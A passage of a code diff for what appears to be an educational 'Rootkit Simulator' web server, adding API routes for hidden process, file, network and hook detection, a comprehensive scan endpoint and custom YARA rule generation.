+        }, { headers: corsHeaders });
+      }
+
+      // ===== NEW: Network Hiding Detection =====
+      if (path === '/api/detect/network' && method === 'POST') {
+        const result = DetectionEngine.detectHiddenConnections();
+        
+        return Response.json({
+          success: true,
+          data: result,
+          timestamp: new Date().toISOString()
+        }, { headers: corsHeaders });
+      }
+
+      // ===== NEW: Hook Detection =====
+      if (path === '/api/detect/hooks' && method === 'POST') {
+        const result = DetectionEngine.detectHooks();
+        
+        return Response.json({
+          success: true,
+          data: result,
+          timestamp: new Date().toISOString()
+        }, { headers: corsHeaders });
+      }
+
+      // ===== NEW: Comprehensive Scan =====
+      if (path === '/api/scan/comprehensive' && method === 'POST') {
+        const body = await req.json();
+        const result = DetectionEngine.runComprehensiveScan(body.targetInfo);
+        
+        return Response.json({
+          success: true,
+          data: result,
+          timestamp: new Date().toISOString()
+        }, { headers: corsHeaders });
+      }
+
       // ===== YARA RULE GENERATOR =====
 
       // Generate YARA rule
-      if (path === '/api/yara/generate/:type' && method === 'GET') {
+      if (path.match(/^\/api\/yara\/generate/) && method === 'GET') {
         const rootkitType = path.split('/')[4];
+        
+        if (rootkitType === 'custom') {
+          const indicators = url.searchParams.get('indicators')?.split(',') || [];
+          const ruleName = url.searchParams.get('name') || 'Custom_Rootkit';
+          const rule = RootkitYARAGenerator.generateCustomRule(indicators, ruleName);
+          return Response.json(rule, { headers: corsHeaders });
+        }
+        
         const rule = RootkitYARAGenerator.generateRule(rootkitType);
         return Response.json(rule, { headers: corsHeaders });
       }
@@ -1060,7 +1640,8 @@ const server = serve({
           recentActivity: [
             { event: 'Rootkit simulation completed', timestamp: new Date().toISOString(), type: 'info' },
             { event: 'Detection scan initiated', timestamp: new Date(Date.now() - 3600000).toISOString(), type: 'info' },
-            { event: 'YARA rule generated', timestamp: new Date(Date.now() - 7200000).toISOString(), type: 'success' }
+            { event: 'YARA rule generated', timestamp: new Date(Date.now() - 7200000).toISOString(), type: 'success' },
+            { event: 'Comprehensive scan performed', timestamp: new Date(Date.now() - 10800000).toISOString(), type: 'success' }
           ]
         }, { headers: corsHeaders });
       }
@@ -1076,6 +1657,11 @@ const server = serve({
           'GET /api/hooks/:id',
           'GET /api/detection',
           'POST /api/scan',
+          'POST /api/scan/comprehensive',
+          'POST /api/detect/processes',
+          'POST /api/detect/files',
+          'POST /api/detect/network',
+          'POST /api/detect/hooks',
           'GET /api/yara/generate/:type',
           'POST /api/simulate',
           'GET /api/dashboard'
@@ -1092,5 +1678,8 @@ const server = serve({
   }
 });
 
-console.log(`👾 Rootkit Simulator running on http://localhost:${PORT}`);
+console.log(`👾 Rootkit Simulator v3.0 running on http://localhost:${PORT}`);
 console.log(`   Features: Technique Database, Hooking Explanation, Detection Methods`);
+console.log(`   Enhanced: Hidden Process/File/Network Detection, Comprehensive Analysis`);
+
+export { server };
